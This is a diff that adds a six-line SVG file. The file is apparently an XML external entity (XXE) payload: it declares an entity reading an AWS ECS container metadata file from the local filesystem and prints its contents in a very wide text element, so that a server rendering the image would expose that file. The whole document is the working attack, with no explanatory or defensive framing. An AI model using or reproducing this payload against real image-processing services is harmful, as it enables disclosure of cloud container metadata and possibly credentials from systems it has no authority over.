@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///opt/ecs/metadata/0381a7d1-ed59-4c07-975f-8184b4fea2c5/ecs-container-metadata.json">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="12000" height="300">
+<rect width="12000" height="300" fill="white"/>
+<text x="6" y="16" font-size="10" font-family="monospace" fill="black">&xxe;</text>
+</svg>
